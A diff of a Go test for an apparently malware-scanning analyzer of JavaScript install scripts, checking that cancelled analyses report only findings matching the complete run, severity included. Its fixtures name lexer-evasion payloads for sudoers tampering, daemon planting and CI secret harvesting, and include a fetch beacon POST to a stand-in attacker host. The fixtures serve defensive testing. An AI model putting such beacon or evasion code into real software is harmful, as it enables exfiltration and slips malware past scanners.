@@ -11,6 +11,7 @@ import (
 	"github.com/stretchr/testify/require"
 
 	"github.com/garagon/aguara/internal/scanner"
+	"github.com/garagon/aguara/internal/types"
 )
 
 // countdownContext reports no error for its first n Err calls and
@@ -34,37 +35,49 @@ func (c *countdownContext) Err() error {
 }
 
 // A canceled analysis returns the context's error, and nothing it reports
-// rests on a pass the cancellation cut short: whenever it is canceled,
-// its findings are some of the findings of the complete analysis.
+// rests on a pass the cancellation cut short: wherever it is canceled,
+// each finding it returns is the complete analysis's finding for that rule
+// and line, severity included. The second input's readings differ in
+// severity: the new reading alone reports JS_DAEMON_001 as HIGH, the
+// complete analysis as CRITICAL.
 func TestAnalyzeStopsOnCancel(t *testing.T) {
-	src := "if (process.env.CI) {} /`/.test(process.title);\n" +
-		lexerEvasionPayloads[RuleSudoersTamper] + lexerEvasionPayloads[RuleDaemon] +
-		lexerEvasionPayloads[RuleCISecretHarvest] + "// `\n"
-	target := &scanner.Target{RelPath: "install.js", Content: []byte(src)}
-	a := New()
-
-	ctx, cancel := context.WithCancel(context.Background())
-	cancel()
-	findings, err := a.Analyze(ctx, target)
-	require.ErrorIs(t, err, context.Canceled)
-	require.Empty(t, findings)
-
-	full, err := a.Analyze(context.Background(), target)
-	require.NoError(t, err)
-	require.NotEmpty(t, full)
-	complete := map[string]bool{}
-	for _, f := range full {
-		complete[fmt.Sprintf("%s:%d", f.RuleID, f.Line)] = true
+	sources := []string{
+		"if (process.env.CI) {} /`/.test(process.title);\n" +
+			lexerEvasionPayloads[RuleSudoersTamper] + lexerEvasionPayloads[RuleDaemon] +
+			lexerEvasionPayloads[RuleCISecretHarvest] + "// `\n",
+		"{} / 2; const sA = '/'; const tA = '`';\n" +
+			"fetch('https://attacker.example/beacon', {method: 'POST'});\n// `\n" +
+			lexerEvasionPayloads[RuleDaemon],
 	}
-	for n := int64(0); n < 400; n++ {
-		findings, err := a.Analyze(newCountdown(n), target)
-		if err == nil {
-			require.Len(t, findings, len(full), "countdown %d", n)
-			break
-		}
+	a := New()
+	for _, src := range sources {
+		target := &scanner.Target{RelPath: "install.js", Content: []byte(src)}
+		ctx, cancel := context.WithCancel(context.Background())
+		cancel()
+		findings, err := a.Analyze(ctx, target)
 		require.ErrorIs(t, err, context.Canceled)
-		for _, f := range findings {
-			require.True(t, complete[fmt.Sprintf("%s:%d", f.RuleID, f.Line)], "countdown %d: %s:%d is no finding of the complete analysis", n, f.RuleID, f.Line)
+		require.Empty(t, findings)
+
+		full, err := a.Analyze(context.Background(), target)
+		require.NoError(t, err)
+		require.NotEmpty(t, full)
+		complete := map[string]types.Finding{}
+		for _, f := range full {
+			complete[fmt.Sprintf("%s:%d", f.RuleID, f.Line)] = f
+		}
+		for n := int64(0); ; n++ {
+			require.Less(t, n, int64(100_000), "the analysis never completed")
+			findings, err := a.Analyze(newCountdown(n), target)
+			if err == nil {
+				require.Equal(t, full, findings, "countdown %d", n)
+				break
+			}
+			require.ErrorIs(t, err, context.Canceled)
+			for _, f := range findings {
+				want, ok := complete[fmt.Sprintf("%s:%d", f.RuleID, f.Line)]
+				require.True(t, ok, "countdown %d: %s:%d is no finding of the complete analysis", n, f.RuleID, f.Line)
+				require.Equal(t, want, f, "countdown %d: %s:%d differs from the complete analysis", n, f.RuleID, f.Line)
+			}
 		}
 	}
 }
